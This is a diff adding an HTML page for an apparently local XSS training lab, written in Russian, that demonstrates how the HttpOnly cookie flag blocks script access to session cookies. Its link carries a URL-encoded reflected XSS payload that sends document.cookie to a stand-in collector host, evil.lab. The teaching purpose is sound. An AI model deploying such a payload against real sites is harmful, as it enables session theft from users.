@@ -1,0 +1,34 @@
+<!DOCTYPE html>
+<html lang="ru">
+<head>
+  <meta charset="utf-8">
+  <title>XSS — HttpOnly: негативный тест</title>
+  <link rel="stylesheet" href="/static/style.css">
+</head>
+<body>
+  <div class="container">
+    <h1>XSS — негативный тест: HttpOnly</h1>
+
+    <div class="warn">
+      ⚠️ Учебная лаба. Только локально.
+    </div>
+
+    <div class="card">
+      <p><b>Что делаем:</b> XSS-скрипт пытается прочитать
+         <code>document.cookie</code> и отправить на collector.</p>
+      <p><b>Ожидается:</b> в <a href="/log">/log</a> запрос <code>/collect?c=...</code>,
+         но в <code>c=</code> <b>НЕТ</b> сессионной cookie (она помечена <code>HttpOnly</code>).</p>
+      <p><b>Учебный момент:</b> <code>HttpOnly</code> не даёт JS прочитать cookie,
+         но не мешает same-origin действиям через <code>fetch</code> (см. payload выше).</p>
+      <p>
+        <a href="http://target.lab/search?q=%3Cscript%3Enew%20Image%28%29.src%3D%27http%3A%2F%2Fevil.lab%2Fcollect%3Fc%3D%27%2BencodeURIComponent%28document.cookie%29%3C%2Fscript%3E">
+          Открыть сформированный URL поиска →
+        </a>
+      </p>
+    </div>
+
+    <p><a href="/log">Открыть лог collector'а →</a></p>
+    <p><a href="/">← к списку payload'ов</a></p>
+  </div>
+</body>
+</html>
